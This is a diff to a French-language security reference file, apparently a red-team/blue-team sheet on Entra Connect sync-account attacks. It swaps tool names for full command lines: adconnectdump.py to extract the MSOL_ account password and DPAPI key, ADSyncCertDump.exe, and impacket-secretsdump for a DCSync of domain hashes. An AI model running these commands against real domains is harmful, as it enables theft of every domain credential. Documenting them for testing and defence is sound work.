@@ -32,5 +32,6 @@ sections:
       - "**Parade** : serveur Entra Connect en Tier 0, alerte sur les connexions du compte de synchro, migration vers l'authentification par application."
   - titre: Outils
     points:
-      - "`SyncAttack` (fox-it) — extraction des secrets de synchro"
-      - "`AzureADConnectAuthentication` (dirkjanm) — connexion avec ces identifiants"
+
+      - "`adconnectdump.py -k -no-pass -dc-ip 10.0.0.10 'DOMAINE\\administrateur@aadconnect.domaine.lab'` (dirkjanm/adconnectdump, depuis Windows avec `ADSyncQuery.exe` dans le répertoire) — extrait le mot de passe du compte `MSOL_…` et la clé DPAPI ; `-hashes` ou `domaine/utilisateur:motdepasse@hote` à la place de `-k` ; `ADSyncCertDump.exe <empreinte> <client_id> <tenant_id>` pour les installations à principal de service (2025+)."
+      - "Avec le compte `MSOL_…` : `impacket-secretsdump -just-dc domaine.lab/MSOL_xxxx:motdepasse@10.0.0.10` (DCSync) ; `adconnectdump.py --existing-db --from fichier.txt` hors ligne. Les anciens outils (`SyncAttack`, `AzureADConnectAuthentication`) ne sont plus en ligne."
